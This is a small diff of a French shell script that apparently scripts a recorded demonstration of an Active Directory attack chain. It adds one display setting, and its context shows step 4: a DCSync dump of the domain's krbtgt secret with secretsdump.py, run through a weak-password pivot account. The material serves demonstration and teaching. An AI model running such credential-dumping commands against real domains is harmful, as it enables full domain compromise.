@@ -210,6 +210,7 @@ log '--- Saut 4 : replication des secrets du domaine ---'
 log "Avec son PROPRE mot de passe -- present dans un dictionnaire public de"
 log "2009 -- $PIVOT_USER replique desormais les secrets du domaine."
 
+ECRAN_LIGNES=8
 ECRAN_CLE=1   # etape cle de la video : le secret krbtgt
 trace '18-saut4-dcsync' \
     secretsdump.py -just-dc-user krbtgt \
